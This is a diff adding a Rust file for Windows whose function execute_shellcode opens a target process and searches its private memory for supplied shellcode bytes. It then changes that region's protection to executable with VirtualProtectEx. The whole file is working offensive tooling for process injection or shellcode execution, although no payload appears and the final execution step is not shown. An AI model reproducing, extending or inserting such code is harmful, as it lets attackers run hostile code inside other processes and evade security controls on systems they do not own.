@@ -1,0 +1,202 @@
+use std::ffi::c_void;
+use std::mem;
+use std::path::PathBuf;
+use windows::Win32::Foundation::{CloseHandle, GetLastError, HANDLE};
+use windows::Win32::System::Diagnostics::Debug::ReadProcessMemory;
+use windows::Win32::System::Memory::{
+    MEM_COMMIT, MEM_PRIVATE, MEMORY_BASIC_INFORMATION, PAGE_EXECUTE_READ, PAGE_EXECUTE_READWRITE,
+    PAGE_EXECUTE_WRITECOPY, PAGE_GUARD, PAGE_NOACCESS, PAGE_PROTECTION_FLAGS, PAGE_READONLY,
+    PAGE_READWRITE, PAGE_WRITECOPY, VirtualProtectEx, VirtualQueryEx,
+};
+use windows::Win32::System::SystemInformation::{GetNativeSystemInfo, SYSTEM_INFO};
+use windows::Win32::System::Threading::{
+    OpenProcess, PROCESS_QUERY_INFORMATION, PROCESS_VM_OPERATION, PROCESS_VM_READ, Sleep,
+};
+
+const CHUNK_SIZE: usize = 1024 * 1024;
+// Add cdb_path: U16CString
+pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: PathBuf) -> bool {
+    let process_handle = unsafe {
+        match OpenProcess(
+            PROCESS_VM_OPERATION | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION,
+            false,
+            process_id,
+        ) {
+            Ok(h) => h,
+            Err(e) => {
+                println!("[-] OpenProcess failed: {e}");
+                return false;
+            }
+        }
+    };
+
+    println!("[+] OpenProcess OK (handle = {:?})", process_handle);
+
+    let bytes_to_copy = shellcode.len().min(16);
+    let mut signature = shellcode[..bytes_to_copy].to_vec();
+
+    let mut result = find_pattern_in_remote_process(process_handle, &mut signature);
+    if result == 0 {
+        println!("[-] Signature not found, retrying with full shellcode");
+        unsafe { Sleep(1000) };
+        result = find_pattern_in_remote_process(process_handle, shellcode);
+    }
+
+    if result == 0 {
+        println!("[-] Shellcode not found in process memory");
+        return false;
+    }
+
+    let address = result as *const c_void;
+    let shellcode_size = shellcode.len();
+
+    println!("[+] Shellcode found at address 0x{:x}", result);
+
+    let mut mem_info = MEMORY_BASIC_INFORMATION::default();
+
+    if unsafe {
+        VirtualQueryEx(
+            process_handle,
+            Some(address),
+            &mut mem_info,
+            mem::size_of::<MEMORY_BASIC_INFORMATION>(),
+        )
+    } != 0
+    {
+        println!(
+            "[+] Region @ {:p}: base={:p} size=0x{:X} state=0x{:X} protect=0x{:X} type=0x{:X}",
+            address,
+            mem_info.BaseAddress,
+            mem_info.RegionSize,
+            mem_info.State.0,
+            mem_info.Protect.0,
+            mem_info.Type.0
+        );
+    } else {
+        println!(
+            "[-] VirtualQueryEx failed: {:?} (continuing anyway)",
+            unsafe { GetLastError() }
+        );
+    }
+
+    let mut old_protection = PAGE_PROTECTION_FLAGS(0);
+
+    println!("Changing Protection....");
+    unsafe { Sleep(1000) }
+
+    if unsafe {
+        VirtualProtectEx(
+            process_handle,
+            address,
+            shellcode_size,
+            PAGE_EXECUTE_READ,
+            &mut old_protection,
+        )
+    }
+    .is_err()
+    {
+        println!("[-] VirtualProtectEx failed: {:?}", unsafe {
+            GetLastError()
+        });
+        let _ = unsafe { CloseHandle(process_handle) };
+        return false;
+    }
+
+    println!(
+        "[+] VirtualProtectEx OK: 0x{:x} size={}  old=0x{:x} new=0x{:x}\n",
+        result, shellcode_size, old_protection.0, PAGE_EXECUTE_READ.0
+    );
+
+    true
+}
+
+fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>) -> usize {
+    if pattern.is_empty() {
+        return 0;
+    }
+    let mut sys_info = SYSTEM_INFO::default();
+    unsafe { GetNativeSystemInfo(&mut sys_info) };
+
+    let min_addr = sys_info.lpMinimumApplicationAddress as usize;
+    let max_addr = sys_info.lpMaximumApplicationAddress as usize;
+    let pattern_size = pattern.len();
+
+    let mut buffer: Vec<u8> = Vec::with_capacity(CHUNK_SIZE + pattern_size);
+    let mut address = min_addr;
+    let mut mem_info = MEMORY_BASIC_INFORMATION::default();
+
+    while address < max_addr {
+        unsafe {
+            if VirtualQueryEx(
+                process_handle,
+                Some(address as *const c_void),
+                &mut mem_info,
+                mem::size_of::<MEMORY_BASIC_INFORMATION>(),
+            ) == 0
+            {
+                address += sys_info.dwPageSize as usize;
+                continue;
+            }
+            let mut region_base = mem_info.BaseAddress as usize;
+            let mut region_end = region_base + mem_info.RegionSize;
+
+            let is_private = (mem_info.Type == MEM_PRIVATE);
+            let is_committed = (mem_info.State == MEM_COMMIT);
+            let is_readable = (mem_info.Protect
+                & (PAGE_READONLY
+                    | PAGE_READWRITE
+                    | PAGE_EXECUTE_READ
+                    | PAGE_EXECUTE_READWRITE
+                    | PAGE_WRITECOPY
+                    | PAGE_EXECUTE_WRITECOPY))
+                .0
+                != 0;
+            let is_guarded = (mem_info.Protect & (PAGE_GUARD | PAGE_NOACCESS)).0 != 0;
+
+            if is_private
+                && is_committed
+                && is_readable
+                && !is_guarded
+                && mem_info.RegionSize >= pattern_size
+            {
+                let mut carry = 0; // reset for every region
+                let mut chunk_address = region_base;
+
+                while chunk_address < region_end {
+                    let to_read = CHUNK_SIZE.min(region_end - chunk_address);
+                    buffer.resize(carry + to_read, 0);
+
+                    let mut bytes_read = 0;
+                    let _ = ReadProcessMemory(
+                        process_handle,
+                        chunk_address as *const c_void,
+                        buffer[carry..].as_mut_ptr() as *mut c_void,
+                        to_read,
+                        Some(&mut bytes_read),
+                    );
+                    if bytes_read == 0 {
+                        break; // nothing readable here, move on to the next region
+                    }
+
+                    let total = carry + bytes_read;
+
+                    if let Some(i) = buffer[..total]
+                        .windows(pattern_size)
+                        .position(|w| w == pattern.as_slice())
+                    {
+                        return chunk_address - carry + i;
+                    }
+
+                    // Keep the tail so a pattern split across chunks is still found
+                    let keep = (pattern_size - 1).min(total);
+                    buffer.copy_within(total - keep..total, 0);
+                    carry = keep;
+
+                    chunk_address += bytes_read;
+                }
+            }
+            address = region_end;
+        }
+    }
+    0
+}
